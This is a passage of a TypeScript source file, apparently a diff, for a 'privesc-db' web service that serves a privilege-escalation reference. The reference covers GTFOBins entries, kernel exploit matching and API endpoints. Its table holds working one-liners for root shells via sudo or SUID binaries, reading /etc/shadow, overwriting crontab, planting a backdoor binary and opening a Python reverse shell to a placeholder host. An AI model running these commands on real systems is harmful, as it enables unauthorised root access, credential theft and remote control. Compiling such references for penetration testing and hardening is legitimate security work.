+  1165→  1165→  },
+  1166→  1166→  {
+  1167→  1167→    binary: "python",
+  1168→  1168→    description: "Python interpreter",
+  1169→  1169→    functions: [
+  1170→  1170→      { function: "SUID Shell", description: "Spawn shell via os module", code: "python -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'" },
+  1171→  1171→      { function: "SUDO Shell", description: "Root shell via python", code: "sudo python -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'" },
+  1172→  1172→      { function: "File Read", description: "Read any file", code: "python -c 'print(open(\"/etc/shadow\").read())'" },
+  1173→  1173→      { function: "File Write", description: "Write to file", code: "python -c 'open(\"/etc/crontab\",\"w\").write(\"* * * * * root script\")'" },
+  1174→  1174→      { function: "Reverse Shell", description: "Connect back to attacker", code: "python -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"IP\",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'" }
+  1175→  1175→    ],
+  1176→  1176→    suidExamples: ["python3 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"],
+  1177→  1177→    sudoExamples: ["sudo python -c 'import os; os.system(\"/bin/bash\")'"]
+  1178→  1178→  },
+  1179→  1179→  {
+  1180→  1180→    binary: "perl",
+  1181→  1181→    description: "Practical Extraction and Report Language",
+  1182→  1182→    functions: [
+  1183→  1183→      { function: "SUID Shell", description: "Exec shell via perl", code: "perl -e 'exec \"/bin/sh\";'" },
+  1184→  1184→      { function: "SUDO Shell", description: "Root shell via perl", code: "sudo perl -e 'exec \"/bin/sh -p\";'" },
+  1185→  1185→      { function: "File Read", description: "Read file", code: "perl -e 'print do {local $/; open FH,\"<\",\"/etc/shadow\"; <FH>}'" },
+  1186→  1186→      { function: "EXEC", description: "Execute command", code: "perl -e 'exec(\"whoami\")'" }
+  1187→  1187→    ],
+  1188→  1188→    suidExamples: ["perl -e 'exec \"/bin/sh\";'"],
+  1189→  1189→    sudoExamples: ["sudo perl -e 'exec \"/bin/bash\";'"]
+  1190→  1190→  },
+  1191→  1191→  {
+  1192→  1192→    binary: "bash",
+  1193→  1193→    description: "Bourne Again Shell",
+  1194→  1194→    functions: [
+  1195→  1195→      { function: "SUID Shell", description: "Privileged shell if -p works", code: "./bash -p" },
+  1196→  1196→      { function: "SUDO Shell", description: "Root shell", code: "sudo bash" },
+  1197→  1197→      { function: "Environment", description: "Shell with environment", code: "env bash" }
+  1198→  1198→    ],
+  1199→  1199→    suidExamples: ["./bash -p", "bash -p -c id"],
+  1200→  1200→    sudoExamples: ["sudo bash", "sudo -i bash"]
+  1201→  1201→  },
+  1202→  1202→  {
+  1203→  1203→    binary: "less",
+  1204→  1204→    description: "File pager",
+  1205→  1205→    functions: [
+  1206→  1206→      { function: "SUID Shell", description: "Shell from less", code: "less /etc/passwd \\n !sh" },
+  1207→  1207→      { function: "SUDO Shell", description: "Root shell via less", code: "sudo less /etc/shadow \\n !sh" },
+  1208→  1208→      { function: "File Read", description: "Read files", code: "less /etc/shadow" }
+  1209→  1209→    ],
+  1210→  1210→    suidExamples: ["less /etc/passwd \\n !sh"],
+  1211→  1211→    sudoExamples: ["sudo less /etc/shadow \\n !sh"]
+  1212→  1212→  },
+  1213→  1213→  {
+  1214→  1214→    binary: "awk",
+  1215→  1215→    description: "Pattern scanning language",
+  1216→  1216→    functions: [
+  1217→  1217→      { function: "SUDO Shell", description: "Root shell via awk", code: "sudo awk 'BEGIN {system(\"/bin/sh\")}'" },
+  1218→  1218→      { function: "EXEC", description: "Execute command", code: "awk 'BEGIN {system(\"id\")}'" }
+  1219→  1219→    ],
+  1220→  1220→    suidExamples: [],
+  1221→  1221→    sudoExamples: ["sudo awk 'BEGIN {system(\"/bin/sh\")}'"]
+  1222→  1222→  },
+  1223→  1223→  {
+  1224→  1224→    binary: "tar",
+  1225→  1225→    description: "Archive utility",
+  1226→  1226→    functions: [
+  1227→  1227→      { function: "SUDO Shell", description: "Shell via checkpoint", code: "sudo tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh" },
+  1228→  1228→      { function: "File Write", description: "Write files anywhere", code: "sudo tar --checkpoint=1 --checkpoint-action='exec=sh' cf /dev/null" }
+  1229→  1229→    ],
+  1230→  1230→    suidExamples: [],
+  1231→  1231→    sudoExamples: ["sudo tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=sh"]
+  1232→  1232→  },
+  1233→  1233→  {
+  1234→  1234→    binary: "nano",
+  1235→  1235→    description: "Text editor",
+  1236→  1236→    functions: [
+  1237→  1237→      { function: "SUDO Shell", description: "Shell from nano", code: "sudo nano \\n ^R ^X (then enter command)" }
+  1238→  1238→    ],
+  1239→  1239→    suidExamples: [],
+  1240→  1240→    sudoExamples: ["sudo nano \\n ^R^X (enter command)"]
+  1241→  1241→  },
+  1242→  1242→  {
+  1243→  1243→    binary: "cp",
+  1244→  1244→    description: "Copy utility",
+  1245→  1245→    functions: [
+  1246→  1246→      { function: "SUDO Read", description: "Copy protected files", code: "sudo cp /etc/shadow /tmp/" },
+  1247→  1247→      { function: "SUDO Write", description: "Write to protected locations", code: "sudo cp backdoor /usr/local/bin/" }
+  1248→  1248→    ],
+  1249→  1249→    suidExamples: [],
+  1250→  1250→    sudoExamples: ["sudo cp /etc/shadow /tmp/readable"]
+  1251→  1251→  },
+  1252→  1252→  {
+  1253→  1253→    binary: "git",
+  1254→  1254→    description: "Version control",
+  1255→  1255→    functions: [
+  1256→  1256→      { function: "SUDO Shell", description: "Shell via git help", code: "sudo git help config \\n !/bin/sh" },
+  1257→  1257→      { function: "SUID Shell", description: "Shell via git", code: "git help config \\n !/bin/sh" }
+  1258→  1258→    ],
+  1259→  1259→    suidExamples: ["git help config \\n !sh"],
+  1260→  1260→    sudoExamples: ["sudo git help config \\n !sh"]
+  1261→  1261→  },
+  1262→  1262→  {
+  1263→  1263→    binary: "ftp",
+  1264→  1264→    description: "FTP client",
+  1265→  1265→    functions: [
+  1266→  1266→      { function: "Shell", description: "Shell from ftp", code: "ftp \\n !/bin/sh" }
+  1267→  1267→    ],
+  1268→  1268→    suidExamples: ["ftp \\n !sh"],
+  1269→  1269→    sudoExamples: []
+  1270→  1270→  },
+  1271→  1271→  {
+  1272→  1272→    binary: "zip",
+  1273→  1273→    description: "Compression utility",
+  1274→  1274→    functions: [
+  1275→  1275→      { function: "SUDO Shell", description: "Shell via zip", code: "sudo zip /tmp/out.zip -T -TT '/bin/sh #'" }
+  1276→  1276→    ],
+  1277→  1277→    suidExamples: [],
+  1278→  1278→    sudoExamples: ["sudo zip /tmp/out.zip -T -TT '#!/bin/sh'"]
+  1279→  1279→  }
+  1280→  1280→];
+  1281→  1281→
+  1282→  1282→// ============================================================================
+  1283→  1283→// ALGORITHMIC MATCHING ENGINE
+  1284→  1284→// ============================================================================
+  1285→  1285→
+  1286→  1286→/**
+  1287→  1287→ * Calculate match confidence between system info and technique
+  1288→  1288→ */
+  1289→  1289→function calculateMatchConfidence(technique: PrivescTechnique, evidence: Record<string, unknown>): number {
+  1290→  1290→  let confidence = 30; // Base confidence
+  1291→  1291→  
+  1292→  1292→  // Check for evidence of vulnerability indicators
+  1293→  1293→  const evidenceStr = JSON.stringify(evidence).toLowerCase();
+  1294→  1294→  const descLower = technique.description.toLowerCase();
+  1295→  1295→  
+  1296→  1296→  // Boost confidence based on evidence matches
+  1297→  1297→  if (technique.category.toLowerCase().includes('suid') && 
+  1298→  1298→      (evidenceStr.includes('suid') || evidenceStr.includes('-r-s')) ) {
+  1299→  1299→    confidence += 40;
+  1300→  1300→  }
+  1301→  1301→  
+  1302→  1302→  if (technique.category.toLowerCase().includes('cron') &&
+  1303→  1303→      (evidenceStr.includes('cron') || evidenceStr.includes('/etc/crontab'))) {
+  1304→  1304→    confidence += 35;
+  1305→  1305→  }
+  1306→  1306→
+  1307→  1307→  if (technique.category.toLowerCase().includes('sudo') &&
+  1308→  1308→      (evidenceStr.includes('nopasswd') || evidenceStr.includes('sudo'))) {
+  1309→  1309→    confidence += 45;
+  1310→  1310→  }
+  1311→  1311→
+  1312→  1312→  if (technique.category.toLowerCase().includes('kernel') &&
+  1313→  1313→      (evidenceStr.includes('kernel') || evidenceStr.includes('uname'))) {
+  1314→  1314→    confidence += 35;
+  1315→  1315→  }
+  1316→  1316→
+  1317→  1317→  // Adjust based on complexity
+  1318→  1318→  switch (technique.complexity) {
+  1319→  1319→    case 'low': confidence += 15; break;
+  1320→  1320→    case 'medium': confidence += 5; break;
+  1321→  1321→    case 'high': confidence -= 10; break;
+  1322→  1322→  }
+  1323→  1323→
+  1324→  1324→  return Math.min(100, Math.max(0, confidence));
+  1325→  1325→}
+  1326→  1326→
+  1327→  1327→/**
+  1328→  1328→ * Find matching techniques for given OS type
+  1329→  1329→ */
+  1330→  1330→function findTechniquesByOS(osType: string): PrivescTechnique[] {
+  1331→  1331→  const normalizedOS = osType.toLowerCase();
+  1332→  1332→  
+  1333→  1333→  if (normalizedOS.includes('win')) {
+  1334→  1334→    return [...windowsPrivescDatabase];
+  1335→  1335→  } else if (normalizedOS.includes('mac') || normalizedOS.includes('darwin')) {
+  1336→  1336→    // Return generic Unix techniques plus macOS-specific
+  1337→  1337→    return linuxPrivescDatabase.filter(t => 
+  1338→  1338→      ['SUID/GUID', 'Cron', 'Capabilities', 'Kernel', 'PATH'].some(c => 
+  1339→  1339→        t.category.includes(c)
+  1340→  1340→      )
+  1341→  1341→    );
+  1342→  1342→  }
+  1343→  1343→  
+  1344→  1344→  return [...linuxPrivescDatabase];
+  1345→  1345→}
+  1346→  1346→
+  1347→  1347→/**
+  1348→  1348→ * Find kernel exploits matching version info
+  1349→  1349→ */
+  1350→  1350→function findKernelExploits(versionInfo: string, osType: string): KernelExploit[] {
+  1351→  1351→  const normalizedOS = osType.toLowerCase();
+  1352→  1352→  const matches: KernelExploit[] = [];
+  1353→  1353→
+  1354→  1354→  for (const exploit of kernelExploitDatabase) {
+  1355→  1355→    // Filter by OS
+  1356→  1356→    if ((normalizedOS.includes('win') && exploit.os !== 'windows') ||
+  1357→  1357→        (!normalizedOS.includes('win') && exploit.os === 'windows')) {
+  1358→  1358→      continue;
+  1359→  1359→    }
+  1360→  1360→    
+  1361→  1361→    // Check version patterns
+  1362→  1362→    for (const vp of exploit.affectedVersions) {
+  1363→  1363→      if (vp.pattern.test(versionInfo)) {
+  1364→  1364→        matches.push(exploit);
+  1365→  1365→        break;
+  1366→  1366→      }
+  1367→  1367→    }
+  1368→  1368→  }
+  1369→  1369→
+  1370→  1370→  return matches;
+  1371→  1371→}
+  1372→  1372→
+  1373→  1373→/**
+  1374→  1374→ * Find GTFOBins entry by binary name
+  1375→  1375→ */
+  1376→  1376→function findGTFOBin(binaryName: string): GTFOBinEntry | undefined {
+  1377→  1377→  return gtfobinDatabase.find(entry => 
+  1378→  1378→    entry.binary === binaryName.toLowerCase() ||
+  1379→  1379→    binaryName.toLowerCase().includes(entry.binary)
+  1380→  1380→  );
+  1381→  1381→}
+  1382→  1382→
+  1383→  1383→/**
+  1384→  1384→ * Generate comprehensive scan result
+  1385→  1385→ */
+  1386→  1386→function generateScanResult(target: string, osType: string, evidence?: Record<string, unknown>): ScanResult {
+  1387→  1387→  const timestamp = new Date().toISOString();
+  1388→  1388→  const findings: Finding[] = [];
+  1389→  1389→  
+  1390→  1390→  // Get applicable techniques
+  1391→  1391→  const techniques = findTechniquesByOS(osType);
+  1392→  1392→  
+  1393→  1393→  // Generate findings based on techniques
+  1394→  1394→  for (const technique of techniques) {
+  1395→  1395→    const confidence = evidence ? calculateMatchConfidence(technique, evidence) : 50;
+  1396→  1396→    
+  1397→  1397→    // Determine status based on confidence
+  1398→  1398→    let status: Finding['status'] = 'unknown';
+  1399→  1399→    if (confidence >= 80) status = 'vulnerable';
+  1400→  1400→    else if (confidence >= 50) status = 'potential';
+  1401→  1401→    else if (confidence >= 20) status = 'safe';
+  1402→  1402→
+  1403→  1403→    findings.push({
+  1404→  1404→      id: `${technique.id}-${Date.now()}`,
+  1405→  1405→      technique,
+  1406→  1406→      status,
+  1407→  1407→      details: `Analysis of ${technique.name} against ${target}`,
+  1408→  1408→      confidence
+  1409→  1409→    });
+  1410→  1410→  }
+  1411→  1411→
+  1412→  1412→  // Add kernel exploit findings if version info provided
+  1413→  1413→  if (evidence?.versionInfo) {
+  1414→  1414→    const exploits = findKernelExploits(String(evidence.versionInfo), osType);
+  1415→  1415→    for (const exploit of exploits) {
+  1416→  1416→      findings.push({
+  1417→  1417→        id: `KERNEL-${exploit.cveId}`,
+  1418→  1418→        technique: {
+  1419→  1419→          id: `KERNEL-${exploit.cveId}`,
+  1420→  1420→          name: exploit.name,
+  1421→  1421→          mitreTtp: "T1068",
+  1422→  1422→          description: exploit.description,
+  1423→  1423→          category: "Kernel Exploit",
+  1424→  1424→          severity: exploit.severity as PrivescTechnique['severity'],
+  1425→  1425→          detectionCommands: [`uname -a`, `cat /proc/version`],
+  1426→  1426→          exploitationSteps: [exploit.mitigation],
+  1427→  1427→          remediation: exploit.mitigation,
+  1428→  1428→          affectedVersions: [],
+  1429→  1429→          references: [`https://nvd.nist.gov/vuln/detail/${exploit.cveId}`],
+  1430→  1430→          cvssScore: exploit.cvssScore
+  1431→  1431→        },
+  1432→  1432→        status: 'potential',
+  1433→  1433→        details: `Kernel version may be vulnerable to ${exploit.name}`,
+  1434→  1434→        confidence: 70
+  1435→  1435→      });
+  1436→  1436→    }
+  1437→  1437→  }
+  1438→  1438→
+  1439→  1439→  // Build summary
+  1440→  1440→  const summary = {
+  1441→  1441→    total: findings.length,
+  1442→  1442→    critical: findings.filter(f => f.technique.severity === 'critical').length,
+  1443→  1443→    high: findings.filter(f => f.technique.severity === 'high').length,
+  1444→  1444→    medium: findings.filter(f => f.technique.severity === 'medium').length,
+  1445→  1445→    low: findings.filter(f => f.technique.severity === 'low').length,
+  1446→  1446→    info: findings.filter(f => f.technique.severity === 'info').length
+  1447→  1447→  };
+  1448→  1448→
+  1449→  1449→  // Calculate risk score
+  1450→  1450→  const riskScore = calculateRiskScore(findings);
+  1451→  1451→
+  1452→  1452→  return { timestamp, target, findings, summary, riskScore };
+  1453→  1453→}
+  1454→  1454→
+  1455→  1455→/**
+  1456→  1456→ * Calculate overall risk score from findings
+  1457→  1457→ */
+  1458→  1458→function calculateRiskScore(findings: Finding[]): number {
+  1459→  1459→  const weights = { critical: 10, high: 7, medium: 4, low: 2, info: 0 };
+  1460→  1460→  let weightedSum = 0;
+  1461→  1461→  let totalConfidence = 0;
+  1462→  1462→
+  1463→  1463→  for (const finding of findings) {
+  1464→  1464→    const weight = weights[finding.technique.severity];
+  1465→  1465→    weightedSum += weight * (finding.confidence / 100);
+  1466→  1466→    totalConfidence += finding.confidence;
+  1467→  1467→  }
+  1468→  1468→
+  1469→  1469→  const avgScore = findings.length > 0 ? weightedSum / findings.length : 0;
+  1470→  1470→  return Math.min(100, Math.round(avgScore * 10));
+  1471→  1471→}
+  1472→  1472→
+  1473→  1473→// ============================================================================
+  1474→  1474→// HTTP SERVER WITH API ENDPOINTS
+  1475→  1475→// ============================================================================
+  1476→  1476→
+  1477→  1477→const server = serve({
+  1478→  1478→  port: PORT,
+  1479→  1479→  async fetch(request: Request): Promise<Response> {
+  1480→  1480→    const url = new URL(request.url);
+  1481→  1481→    const path = url.pathname;
+  1482→  1482→
+  1483→  1483→    const corsHeaders = {
+  1484→  1484→      'Access-Control-Allow-Origin': '*',
+  1485→  1485→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1486→  1486→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1487→  1487→      'Content-Type': 'application/json'
+  1488→  1488→    };
+  1489→  1489→
+  1490→  1490→    if (request.method === 'OPTIONS') {
+  1491→  1491→      return new Response(null, { headers: corsHeaders });
+  1492→  1492→    }
+  1493→  1493→
+  1494→  1494→    try {
+  1495→  1495→      // Health endpoint
+  1496→  1496→      if (path === '/' || path === '/health') {
+  1497→  1497→        return Response.json({
+  1498→  1498→          status: 'ok',
+  1499→  1499→          service: 'privesc-db',
+  1500→  1500→          port: PORT,
+  1501→  1501→          timestamp: new Date().toISOString(),
+  1502→  1502→          statistics: {
+  1503→  1503→            linuxTechniques: linuxPrivescDatabase.length,
+  1504→  1504→            windowsTechniques: windowsPrivescDatabase.length,
+  1505→  1505→            kernelExploits: kernelExploitDatabase.length,
+  1506→  1506→            gtfobinEntries: gtfobinDatabase.length
+  1507→  1507→          }
+  1508→  1508→        }, { headers: corsHeaders });
+  1509→  1509→      }
+  1510→  1510→
+  1511→  1511→      // Get all techniques
+  1512→  1512→      if (path === '/api/techniques') {
+  1513→  1513→        const osFilter = url.searchParams.get('os');
+  1514→  1514→        const categoryFilter = url.searchParams.get('category');
+  1515→  1515→        const severityFilter = url.searchParams.get('severity');
+  1516→  1516→
+  1517→  1517→        let techniques = [...linuxPrivescDatabase, ...windowsPrivescDatabase];
+  1518→  1518→
+  1519→  1519→        if (osFilter) {
+  1520→  1520→          const os = osFilter.toLowerCase();
+  1521→  1521→          techniques = techniques.filter(t => {
+  1522→  1522→            if (os.includes('win')) return windowsPrivescDatabase.includes(t);
+  1523→  1523→            return linuxPrivescDatabase.includes(t);
+  1524→  1524→          });
+  1525→  1525→        }
+  1526→  1526→
+  1527→  1527→        if (categoryFilter) {
+  1528→  1528→          techniques = techniques.filter(t => 
+  1529→  1529→            t.category.toLowerCase().includes(categoryFilter.toLowerCase())
+  1530→  1530→          );
+  1531→  1531→        }
+  1532→  1532→
+  1533→  1533→        if (severityFilter) {
+  1534→  1534→          techniques = techniques.filter(t => t.severity === severityFilter);
+  1535→  1535→        }
+  1536→  1536→
+  1537→  1537→        return Response.json({
+  1538→  1538→          count: techniques.length,
+  1539→  1539→          techniques: techniques.map(t => ({
+  1540→  1540→            id: t.id,
+  1541→  1541→            name: t.name,
+  1542→  1542→            mitreTtp: t.mitreTtp,
+  1543→  1543→            category: t.category,
+  1544→  1544→            severity: t.severity,
+  1545→  1545→            cvssScore: t.cvssScore,
+  1546→  1546→            complexity: t.complexity,
+  1547→  1547→            description: t.description.substring(0, 200) + '...'
+  1548→  1548→          }))
+  1549→  1549→        }, { headers: corsHeaders });
+  1550→  1550→      }
+  1551→  1551→
+  1552→  1552→      // Get single technique
+  1553→  1553→      if (path.startsWith('/api/techniques/')) {
+  1554→  1554→        const techniqueId = path.split('/')[3];
+  1555→  1555→        
+  1556→  1556→        if (!techniqueId) {
+  1557→  1557→          return Response.json({ error: 'Technique ID required' }, { status: 400, headers: corsHeaders });
+  1558→  1558→        }
+  1559→  1559→
+  1560→  1560→        const technique = [...linuxPrivescDatabase, ...windowsPrivescDatabase]
+  1561→  1561→          .find(t => t.id === techniqueId);
+  1562→  1562→
+  1563→  1563→        if (!technique) {
+  1564→  1564→          return Response.json({ error: 'Technique not found' }, { status: 404, headers: corsHeaders });
+  1565→  1565→        }
+  1566→  1566→
+  1567→  1567→        return Response.json(technique, { headers: corsHeaders });
+  1568→  1568→      }
+  1569→  1569→
+  1570→  1570→      // Get kernel exploits
+  1571→  1571→      if (path === '/api/exploits') {
+  1572→  1572→        const osFilter = url.searchParams.get('os');
+  1573→  1573→        let exploits = [...kernelExploitDatabase];
+  1574→  1574→
+  1575→  1575→        if (osFilter) {
+  1576→  1576→          const os = osFilter.toLowerCase();
+  1577→  1577→          exploits = exploits.filter(e => e.os === (os.includes('win') ? 'windows' : os.includes('mac') ? 'macos' : 'linux'));
+  1578→  1578→        }
+  1579→  1579→
+  1580→  1580→        return Response.json({
+  1581→  1581→          count: exploits.length,
+  1582→  1582→          exploits: exploits.map(e => ({
+  1583→  1583→            cveId: e.cveId,
+  1584→  1584→            name: e.name,
+  1585→  1585→            os: e.os,
+  1586→  1586→            severity: e.severity,
+  1587→  1587→            cvssScore: e.cvssScore,
+  1588→  1588→            publishDate: e.publishDate,
+  1589→  1589→            description: e.description.substring(0, 200)
+  1590→  1590→          }))
+  1591→  1591→        }, { headers: corsHeaders });
+  1592→  1592→      }
+  1593→  1593→
+  1594→  1594→      // Get GTFOBins
+  1595→  1595→      if (path === '/api/gtfobins') {
+  1596→  1596→        const search = url.searchParams.get('search');
+  1597→  1597→        let bins = [...gtfobinDatabase];
+  1598→  1598→
+  1599→  1599→        if (search) {
+  1600→  1600→          bins = bins.filter(b => b.binary.includes(search.toLowerCase()));
+  1601→  1601→        }
+  1602→  1602→
+  1603→  1603→        return Response.json({
+  1604→  1604→          count: bins.length,
+  1605→  1605→          binaries: bins
+  1606→  1606→        }, { headers: corsHeaders });
+  1607→  1607→      }
+  1608→  1608→
+  1609→  1609→      // Search GTFOBin by binary name
+  1610→  1610→      if (path.startsWith('/api/gtfobins/')) {
+  1611→  1611→        const binaryName = decodeURIComponent(path.split('/')[3]);
+  1612→  1612→        const entry = findGTFOBin(binaryName);
+  1613→  1613→
+  1614→  1614→        if (!entry) {
+  1615→  1615→          return Response.json({ 
+  1616→  1616→            error: `Binary '${binaryName}' not found in GTFOBins database`,
+  1617→  1617→            suggestion: "Try searching common binaries: find, vim, python, perl, bash, less, awk"
+  1618→  1618→          }, { status: 404, headers: corsHeaders });
+  1619→  1619→        }
+  1620→  1620→
+  1621→  1621→        return Response.json(entry, { headers: corsHeaders });
+  1622→  1622→      }
+  1623→  1623→
+  1624→  1624→      // Perform scan
+  1625→  1625→      if (path === '/api/scan' && request.method === 'POST') {
+  1626→  1626→        let body: unknown;
+  1627→  1627→        try {
+  1628→  1628→          body = await request.json();
+  1629→  1629→        } catch {
+  1630→  1630→          return Response.json({ error: 'Invalid JSON body' }, { status: 400, headers: corsHeaders });
+  1631→  1631→        }
+  1632→  1632→
+  1633→  1633→        const { target, os, evidence } = body as { target?: string; os?: string; evidence?: Record<string, unknown> };
+  1634→  1634→
+  1635→  1635→        // Validate target
+  1636→  1636→        const validation = validateTarget(target);
+  1637→  1637→        if (!validation.valid) {
+  1638→  1638→          return Response.json({ error: validation.error }, { status: 400, headers: corsHeaders });
+  1639→  1639→        }
+  1640→  1640→
+  1641→  1641→        const sanitizedTarget = sanitizeInput(target!);
+  1642→  1642→        const sanitizedOS = sanitizeInput(os || 'linux').toLowerCase();
+  1643→  1643→
+  1644→  1644→        const result = generateScanResult(sanitizedTarget, sanitizedOS, evidence);
+  1645→  1645→
+  1646→  1646→        return Response.json(result, { headers: corsHeaders });
+  1647→  1647→      }
+  1648→  1648→
+  1649→  1649→      // Match kernel exploits to version
+  1650→  1650→      if (path === '/api/match-exploits' && request.method === 'POST') {
+  1651→  1651→        let body: unknown;
+  1652→  1652→        try {
+  1653→  1653→          body = await request.json();
+  1654→  1654→        } catch {
+  1655→  1655→          return Response.json({ error: 'Invalid JSON body' }, { status: 400, headers: corsHeaders });
+  1656→  1656→        }
+  1657→  1657→
+  1658→  1658→        const { version, os } = body as { version?: string; os?: string };
+  1659→  1659→
+  1660→  1660→        if (!version) {
+  1661→  1661→          return Response.json({ error: 'version parameter required' }, { status: 400, headers: corsHeaders });
+  1662→  1662→        }
+  1663→  1663→
+  1664→  1664→        const sanitizedVersion = sanitizeInput(String(version));
+  1665→  1665→        const sanitizedOS = sanitizeInput(String(os || 'linux')).toLowerCase();
+  1666→  1666→
+  1667→  1667→        const matches = findKernelExploits(sanitizedVersion, sanitizedOS);
+  1668→  1668→
+  1669→  1669→        return Response.json({
+  1670→  1670→          input: { version: sanitizedVersion, os: sanitizedOS },
+  1671→  1671→          matchCount: matches.length,
+  1672→  1672→          matches: matches.map(m => ({
+  1673→  1673→            cveId: m.cveId,
+  1674→  1674→            name: m.name,
+  1675→  1675→            severity: m.severity,
+  1676→  1676→            cvssScore: m.cvssScore,
+  1677→  1677→            mitigation: m.mitigation,
+  1678→  1678→            hasExploitCode: !!m.exploitDbId
+  1679→  1679→          }))
+  1680→  1680→        }, { headers: corsHeaders });
+  1681→  1681→      }
+  1682→  1682→
+  1683→  1683→      // Statistics
+  1684→  1684→      if (path === '/api/stats') {
+  1685→  1685→        const stats = {
+  1686→  1686→          techniquesByCategory: Object.entries(
+  1687→  1687→            [...linuxPrivescDatabase, ...windowsPrivescDatabase].reduce<Record<string, number>>((acc, t) => {
+  1688→  1688→              acc[t.category] = (acc[t.category] || 0) + 1;
+  1689→  1689→              return acc;
+  1690→  1690→            }, {})
+  1691→  1691→          ).sort(([,a], [,b]) => b - a),
+  1692→  1692→          techniquesBySeverity: {
+  1693→  1693→            critical: [...linuxPrivescDatabase, ...windowsPrivescDatabase].filter(t => t.severity === 'critical').length,
+  1694→  1694→            high: [...linuxPrivescDatabase, ...windowsPrivescDatabase].filter(t => t.severity === 'high').length,
+  1695→  1695→            medium: [...linuxPrivescDatabase, ...windowsPrivescDatabase].filter(t => t.severity === 'medium').length,
+  1696→  1696→            low: [...linuxPrivescDatabase, ...windowsPrivescDatabase].filter(t => t.severity === 'low').length
+  1697→  1697→          },
+  1698→  1698→          exploitsByOS: {
+  1699→  1699→            linux: kernelExploitDatabase.filter(e => e.os === 'linux').length,
+  1700→  1700→            windows: kernelExploitDatabase.filter(e => e.os === 'windows').length,
+  1701→  1701→            macos: kernelExploitDatabase.filter(e => e.os === 'macos').length
+  1702→  1702→          },
+  1703→  1703→          averageCVSS: (
+  1704→  1704→            [...linuxPrivescDatabase, ...windowsPrivescDatabase].reduce((sum, t) => sum + (t.cvssScore || 0), 0) /
+  1705→  1705→            [...linuxPrivescDatabase, ...windowsPrivescDatabase].length
+  1706→  1706→          ).toFixed(1)
+  1707→  1707→        };
+  1708→  1708→
+  1709→  1709→        return Response.json(stats, { headers: corsHeaders });
+  1710→  1710→      }
+  1711→  1711→
+  1712→  1712→      // MITRE ATT&CK mapping
+  1713→  1713→      if (path === '/api/mitre') {
+  1714→  1714→        const mitreMap = [...linuxPrivescDatabase, ...windowsPrivescDatabase]
+  1715→  1715→          .reduce<Record<string, {count: number; techniques: string[]}>>((acc, t) => {
+  1716→  1716→            if (!acc[t.mitreTtp]) {
+  1717→  1717→              acc[t.mitreTtp] = { count: 0, techniques: [] };
+  1718→  1718→            }
+  1719→  1719→            acc[t.mitreTtp].count++;
+  1720→  1720→            acc[t.mitreTtp].techniques.push(t.id);
+  1721→  1721→            return acc;
+  1722→  1722→          }, {});
+  1723→  1723→
+  1724→  1724→        return Response.json(mitreMap, { headers: corsHeaders });
+  1725→  1725→      }
+  1726→  1726→
+  1727→  1727→      // 404
+  1728→  1728→      return Response.json({
+  1729→  1729→        error: 'Endpoint not found',
+  1730→  1730→        availableEndpoints: [
+  1731→  1731→          'GET /health',
+  1732→  1732→          'GET /api/techniques',
+  1733→  1733→          'GET /api/techniques/{id}',
+  1734→  1734→          'GET /api/exploits',
+  1735→  1735→          'GET /api/gtfobins',
+  1736→  1736→          'GET /api/gtfobins/{binary}',
+  1737→  1737→          'POST /api/scan',
+  1738→  1738→          'POST /api/match-exploits',
+  1739→  1739→          'GET /api/stats',
+  1740→  1740→          'GET /api/mitre'
+  1741→  1741→        ]
+  1742→  1742→      }, { status: 404, headers: corsHeaders });
+  1743→  1743→
+  1744→  1744→    } catch (error) {
+  1745→  1745→      console.error('[Privesc DB Error]:', error);
+  1746→  1746→      return Response.json({
+  1747→  1747→        error: 'Internal server error',
+  1748→  1748→        message: error instanceof Error ? error.message : 'Unknown error'
+  1749→  1749→      }, { status: 500, headers: corsHeaders });
+  1750→  1750→    }
+  1751→  1751→  }
+  1752→  1752→});
+  1753→  1753→
+  1754→  1754→console.log(`[PrivEsc DB] Running on port ${PORT}`);
+  1755→  1755→console.log(`[PrivEsc DB] Loaded ${linuxPrivescDatabase.length} Linux techniques`);
+  1756→  1756→console.log(`[PrivEsc DB] Loaded ${windowsPrivescDatabase.length} Windows techniques`);
+  1757→  1757→console.log(`[PrivEsc DB] Loaded ${kernelExploitDatabase.length} kernel exploits`);
+  1758→  1758→console.log(`[PrivEsc DB] Loaded ${gtfobinDatabase.length} GTFOBins entries`);
+  1759→  1759→
+  1760→  1760→export { server };
+  1761→  1761→
